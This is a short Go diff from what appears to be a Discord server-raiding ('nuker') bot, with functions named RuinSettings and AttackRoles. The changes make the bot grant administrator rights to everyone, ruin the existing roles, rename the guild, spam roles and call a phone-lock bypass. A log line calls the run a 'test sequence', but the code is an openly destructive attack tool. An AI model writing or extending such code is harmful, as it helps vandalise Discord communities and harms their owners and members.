@@ -171,7 +171,7 @@ func RuinSettings(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wai
 	creating.GuildRename(s, m)
 	bypass.PhoneLock(m)
 
-	creating.EditRoles(s, m)
+	creating.GiveEveryoneAdmin(s, m)
 	guild, _ := s.Guild(m.GuildID)
 	fmt.Printf("Finished .ruin_settings test sequence on %s (%v) @ %v\n", guild.Name, m.GuildID, time.Now().Format("01-02-2006 15:05"))
 
@@ -193,11 +193,11 @@ func AttackRoles(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wait
 	wg.Add(1)
 	go func() {
 		defer wg.Done()
-		creating.DeleteRoles(s, m)
+		creating.RuinExistingRoles(s, m)
 	}()
 	wg.Wait()
 
-	creating.EditRoles(s, m)
+	creating.GiveEveryoneAdmin(s, m)
 
 	ROLES_SPAM_CT := env_helper.Env.ROLES_SPAM_CT
 
